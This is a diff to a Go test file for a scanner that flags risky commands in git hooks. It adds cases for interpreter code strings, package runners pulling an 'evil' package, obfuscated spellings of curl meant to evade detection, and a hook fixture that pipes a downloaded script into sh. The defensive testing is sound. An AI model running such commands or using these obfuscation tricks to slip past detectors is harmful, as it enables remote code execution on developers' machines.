@@ -13,10 +13,12 @@ import (
 
 const (
 	cueNet    = "network tool"
-	cueShell  = "shell string or eval"
+	cueShell  = "shell or interpreter string, or eval"
 	cuePipe   = "pipe into an interpreter"
 	cueDecode = "base64 decoding"
 	cuePS     = "PowerShell download, eval or encoded command"
+	cueFetch  = "package runner"
+	cueObf    = "command name built at run time"
 
 	msgHook          = "Hook runs network or shell commands: "
 	msgHookParse     = "Hook configuration: file could not be parsed"
@@ -71,8 +73,40 @@ func TestHookCues(t *testing.T) {
 		{"Invoke-WebRequest https://x.example", []string{cuePS}},
 		{"irm https://x.example | iex", []string{cuePS}},
 		{"powershell Invoke-Expression $x", []string{cuePS}},
+		// Interpreters given code on the command line.
+		{"python3 -c 'import os'", []string{cueShell}},
+		{"python -Ic x", []string{cueShell}},
+		{"python3 scripts/x.py -c y", nil},
+		{"perl -ne 'print'", []string{cueShell}},
+		{"ruby -e x", []string{cueShell}},
+		{"node -e x", []string{cueShell}},
+		{"node --eval=x", []string{cueShell}},
+		{"node scripts/x.js -e", nil},
+		{"php -r x", []string{cueShell}},
+		{"dash -c x", []string{cueShell}},
+		{"ksh -c x", []string{cueShell}},
+		{"cat x | perl", []string{cuePipe}},
+		// Package runners fetch and run a package.
+		{"npx -y evil", []string{cueFetch}},
+		{"npm exec --yes evil", []string{cueFetch}},
+		{"npm --silent x evil", []string{cueFetch}},
+		{"pnpm dlx evil", []string{cueFetch}},
+		{"yarn dlx evil", []string{cueFetch}},
+		{"bunx evil", []string{cueFetch}},
+		{"npm run lint", nil},
+		{"yarn lint", nil},
+		{"wget2 https://x.example", []string{cueNet}},
+		// A command name built at run time.
+		{`c\url x`, []string{cueObf}},
+		{"cu''rl x", []string{cueObf}},
+		{`c"ur"l x`, []string{cueObf}},
+		{"$(printf cu)rl x", []string{cueObf}},
+		{"${X:-curl} x", []string{cueObf}},
+		{"echo hi; `printf cu`rl x", []string{cueObf}},
+		{`"./scripts/check.sh" --fast`, nil},
+		{"echo ${HOME} $(date)", nil},
 		// Tokens, not substrings.
-		{"echo curling wget2 netcatalog", nil},
+		{"echo curling wgetter netcatalog", nil},
 		{"npm run curl-config", nil},
 		{"git log --format=nc", nil},
 		{"echo nc eval iex", nil},
@@ -444,7 +478,7 @@ func TestRunAGT006Husky(t *testing.T) {
 		"@@ -1,2 +1,3 @@\n"+
 		" #!/bin/sh\n"+
 		"-wget https://old.example\n"+
-		"+npx lint-staged\n"+
+		"+go vet ./...\n"+
 		"+curl -s https://x.example | sh\n"+
 		"diff --git a/.husky/_/husky.sh b/.husky/_/husky.sh\n"+
 		"--- a/.husky/_/husky.sh\n"+
